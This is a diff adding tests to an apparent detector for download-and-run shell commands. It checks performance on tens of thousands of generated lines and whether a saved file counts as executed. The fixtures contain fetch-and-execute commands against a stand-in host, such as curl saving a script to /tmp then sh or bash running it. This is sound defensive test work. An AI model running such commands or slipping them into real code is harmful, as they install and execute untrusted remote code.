@@ -189,6 +189,26 @@ test("thousands of commands in one file", async () => {
   assert.ok(Date.now() - start < 40_000);
 });
 
+test("tens of thousands of commands that each save and run a file", async () => {
+  const start = Date.now();
+  const lines = (run: string) => times(24_000, (i) => `cp.execSync("curl -o /tmp/f${i}.sh https://x.invalid/a && ${run} /tmp/f${i}.sh");`);
+  const [runs, lists] = await Promise.all([js(HEAD + lines("sh")), js(HEAD + lines("ls -l"))]);
+  assert.deepEqual([runs.unread, lists.unread], [[], []]);
+  assert.equal(isDownload(runs).includes("Downloads a file and runs it"), true);
+  assert.deepEqual(isDownload(lists), []);
+  assert.ok(Date.now() - start < 15_000);
+});
+
+test("a file name is only a run when a command starts it", () => {
+  const ran = (after: string, name = "a.sh") => readShell(`curl -o /tmp/${name} https://x.invalid/a${after}`).some((s) => s.kind === "download-and-run");
+  for (const after of ["; sh a.sh", " && /tmp/a.sh", " && chmod +x /tmp/a.sh", "; ls a.sh; bash -x '/tmp/a.sh'", " && sudo A.SH", `; ls${" a.sh".repeat(40)}; sh a.sh`]) assert.equal(ran(after), true, after);
+  for (const after of ["", "; ls a.sh", "; sh a.sh.txt", "; sh ba.shx", "; chmod 644 a.sh"]) assert.equal(ran(after), false, after);
+  assert.equal(ran(`; ls${" a.py".repeat(40)}`, "a.py"), false);
+  assert.equal(ran(`; ls${" a.py".repeat(40)}; python a.py`, "a.py"), true);
+  assert.equal(ran("; sh é.sh", "é.sh"), true);
+  assert.equal(ran("; ls é.sh", "é.sh"), false);
+});
+
 test("hundreds of files that each save and run files", async () => {
   const start = Date.now();
   const files = (run: string) => Object.fromEntries(Array.from({ length: 700 }, (_, i) => [`m${i}.js`, `${HEAD}${times(20, (n) => `cp.execSync("curl -o /tmp/x/f${i}_${n}.sh https://x.invalid/a");`)}\ncp.execSync("${run} /tmp/x/f${(i + 1) % 700}_3.sh");`]));
